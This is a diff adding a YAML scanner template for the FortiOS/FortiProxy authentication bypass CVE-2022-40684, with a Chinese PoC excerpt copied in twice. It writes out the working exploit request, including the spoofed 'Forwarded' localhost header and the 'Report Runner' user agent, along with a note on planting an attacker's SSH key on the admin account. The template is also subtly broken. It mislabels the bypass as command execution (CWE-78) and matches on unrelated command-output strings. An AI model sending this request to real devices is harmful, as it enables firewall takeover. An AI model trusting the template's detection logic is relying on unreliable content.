@@ -1,0 +1,133 @@
+Id:
+VulnIde: 'vuln-Tss-6162'
+Name: 'Fortinet FortiOS admin 远程命令执行漏洞 CVE-2022-40684'
+CVEId: 'CVE-2022-40684'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: PUT
+    Url: '/api/v2/cmdb/system/admin/admin'
+    Headers: |-
+      Accept: */*
+      Content-Type: application/json
+      Forwarded: for="[127.0.0.1]:8888";by="[127.0.0.1]:8888"
+      User-Agent: Report Runner
+    PostData: |-
+      {"ssh-public-key1": "123"}
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Fortinet FortiOS admin 远程命令执行漏洞 CVE-2022-40684
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EFortinet FortiOS admin 远程命令执行漏洞 CVE-2022-40684%3C/h1%3E
+  %3Ch2%3E漏洞描述%3C/h2%3E
+  %3Cp%3EFortinet 周一指出，上周修补的 CVE-2022-40684 身份验证绕过安全漏洞，正在野外被广泛利用。作为管理界面上的一个身份验证绕过漏洞，远程威胁参与者可利用其登录 FortiGate 防火墙、FortiProxy Web 代理、以及 FortiSwitch Manager（FSWM）本地管理实例%3C/p%3E
+  %3Ch2%3E漏洞影响%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EFortiOS <= 7.2.1、7.2.0、7.0.6、7.0.5、7.0.4、7.0.3、7.0.2、7.0.1、7.0.0
+  FortiProxy <= 7.2.0、7.0.6、7.0.5、7.0.4、7.0.3、7.0.2、7.0.1、7.0.0
+  FortiSwitchManager <= 7.2.0、7.0.0
+  %3C/pre%3E
+  %3Ch2%3E网络测绘%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Etitle="FortiProxy"
+  %3C/pre%3E
+  %3Ch2%3E漏洞复现%3C/h2%3E
+  %3Cp%3E登录页面%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240629/1719665004344982.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E验证POC, 利用时更换 admin用户名及 ssh-public-key1中的 ssh key 添加远程 SSH登录凭证%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPUT /api/v2/cmdb/system/admin/admin HTTP/1.1
+  Host: 
+  Accept: */*
+  Accept-Encoding: gzip, deflate
+  Content-Length: 597
+  Content-Type: application/json
+  Forwarded: for="[127.0.0.1]:8888";by="[127.0.0.1]:8888"
+  User-Agent: Report Runner
+  {"ssh-public-key1": "123"}
+  %3C/pre%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240629/1719665005255103.png" alt="image"
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-11836）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=111836
+  https://poc.xsssql.com/ueditor/php/upload/image/20240629/1719665004344982.png
+  https://poc.xsssql.com/ueditor/php/upload/image/20240629/1719665005255103.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Fortinet FortiOS admin 远程命令执行漏洞 CVE-2022-40684
+    Description: |
+      【语料描述】Fortinet FortiOS admin 远程命令执行漏洞 CVE-2022-40684
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EFortinet FortiOS admin 远程命令执行漏洞 CVE-2022-40684%3C/h1%3E
+      %3Ch2%3E漏洞描述%3C/h2%3E
+      %3Cp%3EFortinet 周一指出，上周修补的 CVE-2022-40684 身份验证绕过安全漏洞，正在野外被广泛利用。作为管理界面上的一个身份验证绕过漏洞，远程威胁参与者可利用其登录 FortiGate 防火墙、FortiProxy Web 代理、以及 FortiSwitch Manager（FSWM）本地管理实例%3C/p%3E
+      %3Ch2%3E漏洞影响%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EFortiOS <= 7.2.1、7.2.0、7.0.6、7.0.5、7.0.4、7.0.3、7.0.2、7.0.1、7.0.0
+      FortiProxy <= 7.2.0、7.0.6、7.0.5、7.0.4、7.0.3、7.0.2、7.0.1、7.0.0
+      FortiSwitchManager <= 7.2.0、7.0.0
+      %3C/pre%3E
+      %3Ch2%3E网络测绘%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Etitle="FortiProxy"
+      %3C/pre%3E
+      %3Ch2%3E漏洞复现%3C/h2%3E
+      %3Cp%3E登录页面%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240629/1719665004344982.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E验证POC, 利用时更换 admin用户名及 ssh-public-key1中的 ssh key 添加远程 SSH登录凭证%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPUT /api/v2/cmdb/system/admin/admin HTTP/1.1
+      Host: 
+      Accept: */*
+      Accept-Encoding: gzip, deflate
+      Content-Length: 597
+      Content-Type: application/json
+      Forwarded: for="[127.0.0.1]:8888";by="[127.0.0.1]:8888"
+      User-Agent: Report Runner
+      {"ssh-public-key1": "123"}
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240629/1719665005255103.png" alt="image"
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-11836）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-11836)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-11836). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
